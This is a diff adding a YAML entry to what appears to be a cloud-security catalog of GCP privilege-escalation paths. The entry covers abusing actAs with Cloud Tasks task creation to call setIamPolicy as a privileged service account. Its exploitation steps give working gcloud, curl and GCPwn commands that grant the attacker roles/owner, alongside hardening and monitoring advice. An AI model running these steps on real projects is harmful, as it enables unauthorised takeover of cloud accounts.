@@ -1,0 +1,243 @@
+id: gcp-cloudtasks-002
+name: iam.serviceAccounts.actAs + cloudtasks.tasks.create
+category: new-actas
+services:
+- iam
+- cloudtasks
+permissions:
+  required:
+  - permission: iam.serviceAccounts.actAs
+    resourceType: service-account
+    resourceConstraints: Must be granted on the target service account; Cloud Tasks enforces actAs at task creation time when the task's httpRequest specifies an auth token for that SA
+  - permission: cloudtasks.tasks.create
+    resourceType: cloudtasksqueue
+    resourceConstraints: Must be granted either at the project level or directly on the specific queue resource; a queue-scoped grant requires zero project-level Cloud Tasks permissions, making this a lower-privilege variant than gcp-cloudtasks-001
+  additional:
+  - permission: cloudtasks.queues.list
+    resourceType: project
+    resourceConstraints: Helpful for enumerating existing Cloud Tasks queues in the project to identify queues the attacker can dispatch tasks on
+  - permission: cloudtasks.queues.get
+    resourceType: cloudtasksqueue
+    resourceConstraints: Useful to verify a specific queue's configuration and confirm it is in RUNNING state before attempting task creation
+  - permission: cloudtasks.tasks.list
+    resourceType: cloudtasksqueue
+    resourceConstraints: Helpful to enumerate tasks on the queue and confirm the attack task was enqueued successfully
+  - permission: resourcemanager.projects.getIamPolicy
+    resourceConstraints: Needed to read the current project IAM policy so the update body for `projects.setIamPolicy` preserves all existing bindings; without it the attacker must overwrite all existing bindings
+  - permission: iam.serviceAccounts.list
+    resourceConstraints: Helpful for enumerating service accounts in the project to identify privileged actAs targets
+  - permission: iam.serviceAccounts.getIamPolicy
+    resourceConstraints: Useful for inspecting service account IAM policies to identify accounts on which the attacker holds `iam.serviceAccounts.actAs`
+description: A principal with `iam.serviceAccounts.actAs` on a privileged service account and `cloudtasks.tasks.create` on an existing Cloud Tasks queue can enqueue an HTTP task whose `httpRequest.oauthToken.serviceAccountEmail` names the target SA, without creating a new queue. This is the lower-privilege variant of `gcp-cloudtasks-001` — the queue already exists and `cloudtasks.queues.create` is not required. Crucially, `cloudtasks.tasks.create` can be granted at the queue resource level (not only at project level), so an attacker whose only Cloud Tasks permission is a binding on a specific queue resource can still execute this path. When the task is dispatched, Cloud Tasks' service agent mints a short-lived OAuth2 access token for the target SA and uses it to authenticate the outbound HTTP request. As with Cloud Scheduler and `gcp-cloudtasks-001`, the `oauthToken` mechanism restricts the target URI to googleapis.com domains and the HTTP response is never returned to the attacker — the attack's value is entirely in the side-effect of the API call executing with the target SA's permissions. The most effective escalation pattern is to call `projects.setIamPolicy` as the target SA to add the attacker's own principal to `roles/owner`. `iam.serviceAccounts.actAs` is enforced by Cloud Tasks at task creation time.
+prerequisites:
+  admin:
+  - An existing Cloud Tasks queue must be accessible to the attacker — either via a project-level `cloudtasks.tasks.create` grant or a queue-resource-scoped grant on a specific queue
+  - A target service account must exist on which the attacker holds `iam.serviceAccounts.actAs`
+  - The target service account must hold a role that includes `resourcemanager.projects.setIamPolicy` (such as `roles/owner` or `roles/resourcemanager.projectIamAdmin`) to enable the `setIamPolicy` escalation path
+  - The Cloud Tasks API must be enabled in the project, and the Cloud Tasks service agent (`service-PROJECT_NUMBER@gcp-sa-cloudtasks.iam.gserviceaccount.com`) must have `roles/cloudtasks.serviceAgent` at project level (auto-configured when the API is enabled)
+  lateral:
+  - An existing Cloud Tasks queue must be accessible to the attacker
+  - A target service account must exist on which the attacker holds `iam.serviceAccounts.actAs`
+  - The target service account must hold permissions to call a Google API that provides useful access or a stepping stone
+exploitationSteps:
+  gcloud:
+  - step: 1
+    command: |
+      gcloud tasks queues list \
+        --location=REGION \
+        --project=PROJECT_ID \
+        --format="value(name)"
+    description: List existing Cloud Tasks queues in the target region to find one the attacker can enqueue tasks on. Requires the additional `cloudtasks.queues.list` permission; if absent, the queue name must be known in advance.
+  - step: 2
+    command: |
+      CURRENT_POLICY=$(gcloud projects get-iam-policy PROJECT_ID --format=json)
+      UPDATED_POLICY=$(echo "$CURRENT_POLICY" | jq \
+        '.bindings += [{"role":"roles/owner","members":["serviceAccount:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com"]}]')
+      TASK_BODY=$(echo "{\"policy\": $UPDATED_POLICY}" | base64 -w 0)
+    description: Read the current project IAM policy (requires the additional `resourcemanager.projects.getIamPolicy` permission) and base64-encode the updated policy as the task body. Building the full updated policy preserves all existing bindings.
+  - step: 3
+    command: |
+      gcloud tasks create-http-task \
+        --queue=EXISTING_QUEUE_NAME \
+        --location=REGION \
+        --url="https://cloudresourcemanager.googleapis.com/v1/projects/PROJECT_ID:setIamPolicy" \
+        --method=POST \
+        --header="Content-Type:application/json" \
+        --body-content="$TASK_BODY" \
+        --oauth-service-account-email=TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --project=PROJECT_ID
+    description: Enqueue an HTTP task on the existing queue targeting `projects.setIamPolicy`, authenticated as the target SA via `oauthToken`. Cloud Tasks enforces `iam.serviceAccounts.actAs` at this step. The task dispatches immediately — no schedule trigger is required. This step requires only `cloudtasks.tasks.create` on the queue; `cloudtasks.queues.create` is not needed.
+  - step: 4
+    command: |
+      gcloud projects get-iam-policy PROJECT_ID \
+        --flatten=bindings \
+        --filter="bindings.members:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com" \
+        --format="value(bindings.role)"
+    description: Verify that the attacker's service account now holds `roles/owner` on the project. Allow ~10–30 seconds for the task to be dispatched and the IAM change to propagate.
+  curl:
+  - step: 1
+    command: |
+      ACCESS_TOKEN=$(gcloud auth print-access-token)
+      CURRENT_POLICY=$(curl -sS \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://cloudresourcemanager.googleapis.com/v1/projects/PROJECT_ID:getIamPolicy" \
+        -X POST -d '{}')
+      UPDATED_POLICY=$(echo "$CURRENT_POLICY" | jq \
+        '.bindings += [{"role":"roles/owner","members":["serviceAccount:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com"]}]')
+      TASK_BODY_B64=$(echo "{\"policy\": $UPDATED_POLICY}" | base64 -w 0)
+    description: Read the current IAM policy via raw API and base64-encode the updated policy for embedding in the Cloud Tasks task body.
+  - step: 2
+    command: |
+      curl -sS -X POST \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        -H "Content-Type: application/json" \
+        "https://cloudtasks.googleapis.com/v2/projects/PROJECT_ID/locations/REGION/queues/EXISTING_QUEUE_NAME/tasks" \
+        -d "$(jq -n \
+          --arg sa 'TARGET_SA@PROJECT_ID.iam.gserviceaccount.com' \
+          --arg body "$TASK_BODY_B64" \
+          '{
+            task: {
+              httpRequest: {
+                url: "https://cloudresourcemanager.googleapis.com/v1/projects/PROJECT_ID:setIamPolicy",
+                httpMethod: "POST",
+                body: $body,
+                headers: {"Content-Type": "application/json"},
+                oauthToken: {
+                  serviceAccountEmail: $sa,
+                  scope: "https://www.googleapis.com/auth/cloud-platform"
+                }
+              }
+            }
+          }')" \
+        | jq -r '.name'
+    description: Enqueue the attack task directly on the existing queue. This requires only `cloudtasks.tasks.create` — no queue creation permission. Cloud Tasks validates `iam.serviceAccounts.actAs` at this step. The HTTP response from `setIamPolicy` is not returned — confirm success by polling the project IAM policy.
+  - step: 3
+    command: |
+      curl -sS -X POST \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://cloudresourcemanager.googleapis.com/v1/projects/PROJECT_ID:getIamPolicy" \
+        -d '{}' | jq '.bindings[] | select(.members[] | contains("ATTACKER_SA@PROJECT_ID"))'
+    description: Confirm that the attacker's SA now appears in the project's `roles/owner` binding.
+  gcpwn:
+  - step: 1
+    command: |
+      modules run exploit_cloudtasks_task_as_sa \
+        --target-sa TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --action make-admin \
+        --project-id PROJECT_ID \
+        --region REGION \
+        --queue-id EXISTING_QUEUE_NAME
+    description: "GCPwn's Cloud Tasks exploitation module with `--queue-id` to use an existing queue instead of creating a new one. `--action make-admin` reads the current project IAM policy, appends a `roles/owner` binding for the calling SA, and enqueues the `setIamPolicy` task on the specified queue. Without `--queue-id` the module attempts to create a new queue first (gcp-cloudtasks-001 behavior). No OAuth2 token is returned — the attack's value is entirely in the side-effect of the API call."
+  - step: 2
+    command: |
+      gcloud projects get-iam-policy PROJECT_ID \
+        --flatten=bindings \
+        --filter="bindings.members:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com" \
+        --format="value(bindings.role)"
+    description: Verify that the attacker's service account now holds `roles/owner` on the project.
+recommendation: |
+  High-powered service accounts combined with overly broad `iam.serviceAccounts.actAs` and queue-accessible `cloudtasks.tasks.create` is what makes this privilege escalation path exploitable.
+
+  - **Avoid privileged service accounts in Cloud Tasks HTTP targets** — Scope each task's service account to only the Google APIs that task actually needs to call.
+  - **Treat queue-level `cloudtasks.tasks.create` grants as project-level risk** — A principal with `tasks.create` on even a single queue and `iam.serviceAccounts.actAs` on a privileged SA can achieve full project escalation. Audit queue IAM policies as carefully as project IAM policies.
+  - **Grant `iam.serviceAccounts.actAs` on specific service accounts, not at project scope** — Bind `roles/iam.serviceAccountUser` or a custom role on the individual service account a task creator needs, never at the project or folder level.
+  - Monitor Cloud Audit Logs for `google.cloud.tasks.v2.CloudTasks.CreateTask` events that specify an `oauthToken.serviceAccountEmail`, especially where `httpRequest.url` points to an IAM or Cloud Resource Manager endpoint.
+  - Alert on tasks created with privileged googleapis.com target URIs such as `cloudresourcemanager.googleapis.com/.../setIamPolicy` or `iam.googleapis.com/.../keys`.
+  - Periodically audit queue-level IAM policies in addition to project-level policies.
+  - Use IAM Recommender and Policy Analyzer to find unused or overly broad `actAs` grants.
+limitations: |
+  Like Cloud Scheduler and `gcp-cloudtasks-001`, Cloud Tasks with `oauthToken` restricts the target URI to googleapis.com domains and does not return the HTTP response body to the attacker. The attack is a single pre-configured API call whose value lies entirely in the side-effect of that call executing as the target SA.
+
+  This path requires an existing Cloud Tasks queue to be accessible. If no queue exists and the attacker lacks `cloudtasks.queues.create`, use `gcp-cloudtasks-001` instead (which creates its own queue). If the attacker has `cloudtasks.tasks.create` only at the queue resource level, they still need to know or discover the queue name.
+
+  The Cloud Tasks service agent must have `roles/cloudtasks.serviceAgent` at project level for token minting; this is auto-configured when the Cloud Tasks API is enabled.
+discoveryAttribution:
+  firstDocumented:
+    author: Seth Art
+    organization: NetSPI
+    source: gcpwn
+    date: 2024
+    link: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+references:
+- title: GCPwn CREATE_CLOUDTASKS_TASK_ON_QUEUE_AS_SA OpenGraph edge - Scott Weston / NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+- title: GCPwn Cloud Tasks exploitation module - Scott Weston / NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/modules/gcp/cloudtasks/exploit
+- title: Configuring HTTP target authentication - Google Cloud Tasks
+  url: https://cloud.google.com/tasks/docs/creating-http-target-tasks#token
+- title: Queue-level access control - Google Cloud Tasks
+  url: https://cloud.google.com/tasks/docs/reference/rest/v2/projects.locations.queues/setIamPolicy
+relatedPaths:
+- gcp-cloudtasks-001
+- gcp-cloudscheduler-001
+- gcp-cloudscheduler-002
+- gcp-cloudbuild-001
+attackVisualization:
+  nodes:
+  - id: start
+    label: Starting Principal
+    type: principal
+    description: The attacker holds `iam.serviceAccounts.actAs` on a target service account and `cloudtasks.tasks.create` on an existing queue — either at the project level or scoped to that specific queue resource. No queue creation permission is required.
+  - id: existing_queue
+    label: Existing Cloud Tasks Queue
+    type: resource
+    description: A pre-existing Cloud Tasks queue in RUNNING state that the attacker has `cloudtasks.tasks.create` on. The attacker does not need to have created this queue; a queue-scoped IAM binding is sufficient.
+  - id: task
+    label: New HTTP Task (oauthToken)
+    type: resource
+    description: An HTTP task enqueued by the attacker whose `httpRequest.oauthToken.serviceAccountEmail` names the target SA and whose `url` is a googleapis.com endpoint. actAs is enforced at task creation.
+  - id: api_call
+    label: Authenticated Google API Call
+    type: payload
+    color: '#99ccff'
+    description: When the task is dispatched, Cloud Tasks' service agent mints an OAuth2 token for the target SA and fires the outbound HTTP request. The API call executes with the target SA's full permissions. The attacker does not receive the token or the HTTP response.
+  - id: admin
+    label: Effective Administrator
+    type: outcome
+    color: '#99ff99'
+    description: The API call modifies GCP state to give the attacker direct administrative access — for example, by calling `projects.setIamPolicy` to add the attacker's own principal to `roles/owner`.
+  - id: limited_access
+    label: Limited Additional Access
+    type: outcome
+    color: '#ffeb99'
+    description: The API call grants the attacker some useful but non-administrative access that may serve as a stepping stone for further escalation.
+  - id: no_access
+    label: No Additional Access
+    type: outcome
+    color: '#cccccc'
+    description: The target SA lacks the specific permission for the chosen API endpoint, or the call produces no useful change in the attacker's access.
+  edges:
+  - from: start
+    to: existing_queue
+    label: cloudtasks.tasks.create (queue-scoped or project-scoped)
+    description: The attacker has `cloudtasks.tasks.create` on the existing queue — granted either at the project level or directly on the queue resource. No queue creation permission is needed.
+  - from: start
+    to: task
+    label: iam.serviceAccounts.actAs + cloudtasks.tasks.create
+    description: The attacker enqueues an HTTP task that pins the target SA as the OAuth identity. actAs is verified at task creation time.
+  - from: existing_queue
+    to: task
+    label: Task enqueued on existing queue
+    description: The task is placed on the existing queue and dispatched immediately according to queue rate limits.
+  - from: task
+    to: api_call
+    label: Task dispatched, Cloud Tasks authenticates as target SA
+    description: Cloud Tasks' service agent mints an OAuth2 token for the target SA and uses it to send the HTTP request to the configured googleapis.com endpoint.
+  - from: api_call
+    to: admin
+    label: If API call grants attacker administrative access
+    branch: A
+    condition: admin
+    description: If the API call modifies IAM state to give the attacker direct project admin access (e.g. `setIamPolicy` adding attacker to `roles/owner`), the attacker gains full project control through their own identity.
+  - from: api_call
+    to: limited_access
+    label: If API call grants narrower access
+    branch: B
+    condition: some_permissions
+    description: The API call grants some useful but non-administrative access that may serve as a stepping stone for further escalation.
+  - from: api_call
+    to: no_access
+    label: If API call does not grant useful access
+    branch: C
+    condition: no_permissions
+    description: The target SA lacks the specific permission for the chosen API endpoint, or the call produces no useful change in the attacker's access.
